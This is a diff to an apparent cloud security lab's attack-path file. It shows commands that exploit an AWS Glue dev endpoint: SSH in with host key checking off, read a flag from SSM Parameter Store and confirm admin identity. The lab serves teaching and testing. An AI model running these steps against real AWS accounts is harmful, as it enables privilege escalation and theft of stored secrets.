@@ -83,7 +83,7 @@ attackMap:
         - description: "Retrieve the endpoint's public address"
           command: "aws glue get-dev-endpoint --endpoint-name pl-glue-001-demo-endpoint --query 'DevEndpoint.PublicAddress' --output text"
         - description: "SSH into the endpoint and verify admin access"
-          command: "ssh -o StrictHostKeyChecking=no -i /tmp/glue-key glue@<endpoint-public-address> 'aws iam list-users --max-items 3 --output table'"
+          command: "ssh -o StrictHostKeyChecking=no -i /tmp/glue-key glue@<endpoint-public-address> 'aws ssm get-parameter --name /pathfinding-labs/flags/glue-001-to-admin --query 'Parameter.Value' --output text'"
         - description: "Confirm the admin role identity on the endpoint"
           command: "ssh -o StrictHostKeyChecking=no -i /tmp/glue-key glue@<endpoint-public-address> 'aws sts get-caller-identity'"
 
